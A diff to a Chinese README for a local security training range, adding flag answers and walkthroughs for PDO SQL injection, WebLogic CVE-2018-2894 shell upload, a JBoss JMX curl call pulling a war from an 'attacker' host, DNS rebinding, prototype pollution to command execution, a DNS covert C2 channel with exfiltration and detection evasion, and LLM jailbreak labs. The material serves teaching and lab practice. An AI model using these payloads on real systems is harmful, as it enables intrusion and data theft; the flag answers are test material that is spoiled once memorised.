@@ -61,10 +61,33 @@ Kerberos（黄金 / 白银票据）→ Log4Shell（组件漏洞）。Java 内存
 | Tomcat 注入 | L3 Ghostcat（1938） | `SECLAB{GHOSTCAT_AJP_1938_READ}` | `WEB-INF/web.xml` 的 description |
 | Tomcat 注入 | L4 fastjson JNDI | `SECLAB{FASTJSON_1224_JNDI_RCE}` | 容器 `/flag_l4`，外带到 attacker |
 | Tomcat 注入 | L5 SpEL `T()` 逃逸 | `SECLAB{SPEL_T_RUNTIME_ESCAPE}` | 容器 `/flag_l5` |
+| Java 中间件上传 | WebLogic L1（CVE-2018-2894） | `SECLAB{WEBLOGIC_CVE2018_2894_WSTC_UPLOAD}` | WebLogic 容器 `/flag_weblogic` |
+| Java 中间件上传 | JBoss L2（JMX 部署 war） | `SECLAB{JBOSS_JMX_WAR_DEPLOY_RCE}` | JBoss 容器 `/flag_jboss` |
+| DNS 重绑定 | L1 TXT 记录 | `FLAG{dns_l1_txt_ttl0_2026}` | DNS 的 TXT 应答（UDP 19553） |
+| DNS 重绑定 | L2 守卫拦内网 IP | `FLAG{dns_l2_guard_block_2026}` | 403 响应的 `hint` 字段 |
+| DNS 重绑定 | L3 TOCTOU 打穿守卫 | `FLAG{dns_l3_toctou_ssrf_2026}` | internal `/flag_l3` |
+| DNS 重绑定 | L4 Host 头同源 | `FLAG{dns_l4_same_origin_2026}` | internal `/flag_l4` |
+| DNS 重绑定 | L5 pin IP 修复 | `FLAG{dns_l5_pinned_fix_2026}` | 502 响应的 `fix_proof` 字段 |
+| 原型链污染 | L1 `__proto__` 污染 | `FLAG{pp_l1_proto_polluted_2026}` | `/api/probe?key=polluted` |
+| 原型链污染 | L2 继承 isAdmin 提权 | `FLAG{pp_l2_admin_bypass_2026}` | `/admin` |
+| 原型链污染 | L3 constructor 绕过 | `FLAG{pp_l3_constructor_bypass_2026}` | `/api/probe?key=bypassed` |
+| 原型链污染 | L4 配置劫持 RCE | `FLAG{pp_l4_config_hijack_rce_2026}` | `/api/diag` 的 output |
+| 原型链污染 | L5 白名单修复 | `FLAG{pp_l5_patch_works_2026}` | `/api/safe-check` |
+| 出网白名单 DNS 隐蔽信道 | L1 连通性对照 | `flag{q112_dns_only_wl_works}` | `egress-beacon/flags/l1.flag` |
+| 出网白名单 DNS 隐蔽信道 | L2 上线 | `flag{q112_checkin_via_txt}` | `egress-beacon/flags/l2.flag` |
+| 出网白名单 DNS 隐蔽信道 | L3 命令外带 | `flag{q112_cmd_over_dns}` | `egress-beacon/flags/l3.flag` |
+| 出网白名单 DNS 隐蔽信道 | L4 读本地缓存 | `flag{q112_exfil_local_cache}` | `egress-beacon/flags/l4.flag` |
+| 出网白名单 DNS 隐蔽信道 | L5 绕检测 | `flag{q112_beacon_evade_detect}` | `egress-beacon/flags/l5.flag` |
+| 纯 JSON API | L1~L6 拼齐提交 | `FLAG{1nfo_l3ak_sqli_n0sql_ssrf_d3l}` | `POST /api/flag`（六段 flag 拼成） |
 
-DVWA、webshell-hunt、ARP、Java 内存马没有 flag：
+DVWA、webshell-hunt、ARP、Java 内存马、PDO 预处理失效没有 flag：
 DVWA 是 18 个模块的练习场，webshell-hunt 的目标是「找齐 9 处后门」，
-ARP 是网络实验，Java 内存马是驻留机制的运行时验证。评价标准都在各自 README 里。
+ARP 是网络实验，Java 内存马是驻留机制的运行时验证。PDO 靶场的判据是
+数据库副产物 `id=2` 的 `name`（`bob` → `pwned`），不是 flag 文件。
+专题实验台（domain-fronting-lab / evasion-lab / mssql-shell-lab / oracle-shell-lab）
+和 AI 安全实验台（DonkAI / llm-jailbreak-lab / agent-error-lab / ai-audit-agents）
+同样不是 flag 制，判据是各自 `verify.py` / 实测报告 / 练习手册里的断言。
+评价标准都在各自 README 里。
 
 ---
 
@@ -826,6 +849,180 @@ JdbcRowSetImpl 的 setter 触发 JNDI lookup，attacker 返回 javaNamingReferen
 
 ---
 
+## 十三D、PDO 预处理失效（19100，独立启动）
+
+三格没有 flag，判据是数据库副产物：先 `curl -s http://127.0.0.1:19100/reset.php`
+清零，再打 payload，最后读 `curl -s http://127.0.0.1:19100/snapshot.php`。
+
+payload：`name; UPDATE users SET name='pwned' WHERE id=2-- `
+
+- L1（`l1.php`，`emulate=true`）：页面无异常，快照 `id2_name=pwned`
+- L2（`l2.php`，`emulate=false`）：页面报 `SQLSTATE[42000] ... 1064`，快照仍是 `bob`
+- L3（`l3.php`，白名单）：页面无异常，SQL 被降级成 `ORDER BY id`，快照仍是 `bob`
+
+一键验证：`python3 pdo-prepare/poc/exp.py`，实测 3/3 通过。
+为什么 `emulate=false` 能挡住、两条经典绕过为什么在 PHP 8.1 上不成立，见
+`pdo-prepare/README.md`。
+
+---
+
+## 十三E、Java 中间件文件上传（19501~19503，独立启动）
+
+两个真实中间件，两类文件上传打法，见 `middleware-upload/README.md`。
+
+**WebLogic 12.2.1.3 · CVE-2018-2894**：开发模式默认开 Web Service Test Client，
+`/ws_utc/config.do` 无需认证。两步组合：
+
+1. `POST /ws_utc/resources/setting/options` 把 `BasicConfigOptions.workDir`
+   改成 WSTC 的 css 静态目录（容器内
+   `/u01/oracle/user_projects/domains/base_domain/servers/AdminServer/tmp/_WL_internal/com.oracle.webservices.wls.ws-testclient-app-wls/4mcj4y/war/css`）
+2. `POST /ws_utc/resources/setting/keystore` multipart 传 `shell.jsp`，
+   返回的 XML 里 `<id>` 是时间戳，文件名 = `<id>_shell.jsp`
+
+访问 `/ws_utc/css/config/keystore/<id>_shell.jsp?f=/flag_weblogic` 拿 flag。
+对照：切 `PRODUCTION_MODE=prod` 后 `config.do` 和 `begin.do` 都返回 404，
+因为生产模式默认不开 WSTC。
+
+**JBoss AS 6.1.0 · JMX Console**：`/jmx-console/` 未认证返回 401，
+弱口令 `admin:vulhub` 登录后调 MBean：
+
+```bash
+curl -u 'admin:vulhub' -G 'http://127.0.0.1:19502/jmx-console/HtmlAdaptor' \
+  --data-urlencode 'action=invokeOp' \
+  --data-urlencode 'name=jboss.system:service=MainDeployer' \
+  --data-urlencode 'methodIndex=17' \
+  --data-urlencode 'arg0=http://attacker:8000/shell.war'
+```
+
+methodIndex 17 是 `deploy(String)`，JBoss 从 attacker 拉 war 部署到 `/shell/`。
+访问 `/shell/shell.jsp?f=/flag_jboss` 拿 flag。对照：去掉 Authorization 头
+或换成错误口令都返回 401。重打前用 methodIndex 4（`undeploy`）清掉旧部署。
+
+一键验证：`python3 middleware-upload/poc/exploit.py weblogic` 和
+`python3 middleware-upload/poc/exploit.py jboss`，纯标准库，实测两条都拿到 flag。
+war 包由 `setup.sh` 用 `zipfile` 现场生成；`WEB-INF/web.xml` 必须写完整根元素，
+自闭合会让 JBoss 6 报 `Premature end of file`。
+
+---
+
+## 十三F、DNS 重绑定（19500 / 19553udp / 19581）
+
+核心只有一句：同一域名第一次解析给公网 IP 过校验，第二次给内网 IP 打进去。
+恶意 DNS 在 `dns-rebinding/dns/dns_server.py`，A 记录按查询次数切换、TTL=0。
+
+**L1** 直接查 TXT（`qtype=16`），flag 在 TXT 应答里。TXT 查询不消耗 A 计数。
+
+**L2** 对照组：`/fetch?url=http://127.0.0.1:19501/flag_l3` 返回 403，
+`hint` 是 flag。`is_blocked()` 把私网 / 回环 / reserved / link-local 全拒。
+
+**L3** 清状态后打 `/fetch?url=http://rebind.lab:19501/flag_l3`：
+守卫 `gethostbyname()` 第 1 次解析得 `1.1.1.1`（公网，放行），
+`urllib` 真正请求时第 2 次解析得 `10.88.5.20`（内网，连上）。
+`/state` 显示 `{"rebind.lab": 2}` 就是两次解析的实证。
+**坑**：别在 `/fetch` 之前手工 `dns_query` 做预检，那会消耗第一次解析导致假阴性。
+
+**L4** `/fetch?url=http://rebind.lab:19501/flag_l4`：internal 要求 `Host: rebind.lab`，
+重绑定后 urllib 用的还是原始域名，Host 天然正确。对应浏览器同源场景。
+
+**L5** `/fetch_safe` 是修复版：校验用哪个 IP 就连哪个 IP（pin），
+只改 Host 头保留域名。打过去连 `1.1.1.1:19501` 必然 502，`fix_proof` 是 flag。
+
+选 IP 的坑：`203.0.113.10`（TEST-NET-3）会被 `ipaddress.is_reserved()` 判 True，
+守卫自己就拒了，必须用 `1.1.1.1` 这种真公网地址。
+
+一键验证：`cd dns-rebinding/poc && python3 verify.py`，五关全过。
+详细的报文拆解、错误推理链见 `dns-rebinding/DNS重绑定-练习手册.md`。
+
+---
+
+## 十三G、JS 原型链污染（19510）
+
+单容器 Node.js（零 npm 依赖），手写递归 merge。三个版本并排：
+`/api/merge`（漏洞）、`/api/merge-filtered`（只拦 `__proto__`）、
+`/api/merge-safe`（`Object.create(null)` + key 白名单）。
+
+**L1** `POST /api/merge` 发 `{"__proto__":{"polluted":"yes"}}`，
+`/api/probe?key=polluted` 读到 `yes`。
+注意 payload 必须是 JSON 文本 —— JS 对象字面量里的 `__proto__` 是 setter，
+改的是对象自己的原型，不产生同名自有属性。
+
+**L2** 污染 `isAdmin:true` 后 `/admin` 返回 200。user 对象是
+`{username:'guest'}`，故意不设 `isAdmin`，让它从原型链继承。
+
+**L3** `/api/merge-filtered` 只跳过 `__proto__`，发
+`{"constructor":{"prototype":{"bypassed":"constructor-path"}}}` 照样污染：
+`target.constructor` 是 Object 函数，递归进 `.prototype` 就是 Object.prototype。
+
+**L4** 污染 `cmd:"cat /flags/l4.flag"`，`/api/diag` 里 `cfg = {}` 从原型链
+继承到 `cmd`，被 execSync 执行。这是教学简化模型，对应真实 EJS 的
+`outputFunctionName` / lodash template 的 `sourceURL`。
+
+**L5** `/api/merge-safe` 后 `/api/state` 的 `injected` 是 `[]`，
+`/api/safe-check` 的 `clean:true`，flag 在响应里。
+
+污染是进程全局状态，每关前必须 `GET /reset` 清场，否则串关。
+
+一键验证：`cd prototype-pollution/poc && python3 verify.py`，五关全过。
+详细的三条错误推理链见 `prototype-pollution/原型链污染-练习手册.md`。
+
+---
+
+## 十三H、出网白名单 + DNS 隐蔽信道（10.88.3.0/24，独立启动）
+
+题库 Q112 配套，5 个 flag 都在 `egress-beacon/flags/l1.flag` ~ `l5.flag`。
+先用连通性对照把结论钉死：**同一个 IP**，TCP/8080 被 iptables DROP 超时，
+UDP/53 正常返回——白名单只放行 DNS，所以后续所有数据都得塞进 DNS 报文。
+
+- L1 `flag{q112_dns_only_wl_works}`：对照 A（TCP 8080 超时）与 B（UDP 53 拿到 flag）
+- L2 `flag{q112_checkin_via_txt}`：主机名用 base32 编码进 `tc.<base32>.t.lab` 上线（DNS 标签大小写不敏感，不能有 `+ / =`）
+- L3 `flag{q112_cmd_over_dns}`：C2 在 TXT 响应里下发命令，员工机解码执行后回传结果
+- L4 `flag{q112_exfil_local_cache}`：读**员工机本地**的 `/opt/employee/secret.txt`；`/flags` 是 c2 的只读卷，员工机看不到，别把「flag 在哪」和「敏感数据在哪」混为一谈
+- L5 `flag{q112_beacon_evade_detect}`：改马子绕检测
+
+起法和自检：
+
+```bash
+cd egress-beacon
+DOCKER_BUILDKIT=0 COMPOSE_DOCKER_CLI_BUILD=0 docker compose -f compose.yml up -d --build
+sh scripts/check.sh                  # 依次打印 5 个 flag，末尾贴 c2 查询日志；=== DONE === 且无 FAIL 即全绿
+docker compose -f compose.yml down
+```
+
+`DOCKER_BUILDKIT=0` 是绕开沙箱不让 rename buildx 活动文件的限制，不是 Dockerfile 的问题。
+逐条命令的「为什么」、错误推理链与 Q112 面试话术见 [`egress-beacon/README.md`](../egress-beacon/README.md)。
+
+## 十三I、纯 JSON API（8899，独立启动）
+
+六关各回显一段 `flag_part`，拼齐 `1nfo_ + l3ak_ + sqli_ + n0sql_ + ssrf_ + d3l`
+得到 `FLAG{1nfo_l3ak_sqli_n0sql_ssrf_d3l}`，再 `POST /api/flag` 提交校验。
+每关提示用 `GET /api/hint?level=N` 取，服务端只认拼好的总 flag。
+
+```bash
+cd json-api-lab
+python3 server.py        # 8899，与 webshell-hunt 同端口，错开起
+python3 probe.py         # 按关卡探测
+```
+
+六关分别是信息泄露、越权字段、SQL 注入、NoSQL 操作符、SSRF 打内网、组合利用；
+逐关请求样例和原理拆解见 [`json-api-lab/练习手册.md`](../json-api-lab/练习手册.md)。
+
+## 十三J、专题实验台与 AI 安全实验台（无 flag）
+
+这八个目录按各自脚本/报告的断言判分，不进 flag 总表：
+
+| 目录 | 判据 |
+|---|---|
+| domain-fronting-lab | `python3 verify.py --rerun`，12/12 |
+| evasion-lab | `python3 verify.py --rerun`，18/18 |
+| mssql-shell-lab | `python3 verify.py`，10/10 |
+| oracle-shell-lab | `python3 probe.py` + `listener.py` + 练习手册三关 |
+| DonkAI | `练习手册.md` 的分项挑战与 detector 判定边界 |
+| llm-jailbreak-lab | `python3.12 eval.py`，证据落盘 `evidence/` |
+| agent-error-lab | `python3.12 experiment.py`，`evidence/error_propagation_report.*` |
+| ai-audit-agents | `python3.12 audit_agents.py`，`pipeline/` 轮次与最终报告 |
+
+---
+
 ## 十四、一键验证
 
 各靶场自带纯标准库的验证脚本，环境起来后直接跑：
@@ -843,14 +1040,27 @@ cd shiro && python3 poc/shiro721_exp.py               # Shiro 721（约 1 分钟
 cd shiro && python3 poc/bypass_exp.py                 # 四个版本的绕过矩阵
 cd replay-adcs && python3 poc/exp.py                   # 重放 + AD CS 五关
 cd replay-adcs && python3 ntlm.py                     # 协议层自测
+cd dns-rebinding/poc && python3 verify.py             # DNS 重绑定五关
+cd prototype-pollution/poc && python3 verify.py       # 原型链污染五关
 ```
 
-上面是根编排里的 11 个。下面三个是独立靶场，**先按各自方式起环境**再跑：
+上面是根编排里的 13 个。下面是独立靶场，**先按各自方式起环境**再跑
+（完整清单见总 README 的「单独启动某一个靶场」）：
 
 ```bash
 ./java-memshell/up.sh && python3 java-memshell/poc/run.py    # 内存马 L0~L4，需宿主 javac
 cd kerberos && sh setup.sh && python3 poc/solve.py            # 黄金 / 白银票据六关
 ./log4shell/up.sh && python3 log4shell/poc/verify.py          # Log4Shell 四关
+./pdo-prepare/up.sh && python3 pdo-prepare/poc/exp.py         # PDO 三格，判据是数据库副产物
+./middleware-upload/up.sh && python3 middleware-upload/poc/exploit.py weblogic   # WebLogic 2894
+python3 middleware-upload/poc/exploit.py jboss                # JBoss JMX 部署 war
+cd egress-beacon && sh scripts/check.sh                       # DNS 隐蔽信道 5 关
+cd json-api-lab && python3 probe.py                           # 纯 JSON API 六关（8899，与 webshell-hunt 错开）
+cd domain-fronting-lab && python3 verify.py --rerun           # T1 12/12
+cd evasion-lab && python3 verify.py --rerun                   # T2 18/18
+cd mssql-shell-lab && python3 verify.py                       # T3 10/10
+cd llm-jailbreak-lab && python3.12 eval.py                    # A2 模拟器量化评测
+cd agent-error-lab && python3.12 experiment.py                # A3 误差传播报告
 ```
 
 都没有第三方依赖，`urllib` + `socket` + `hmac` 手写。
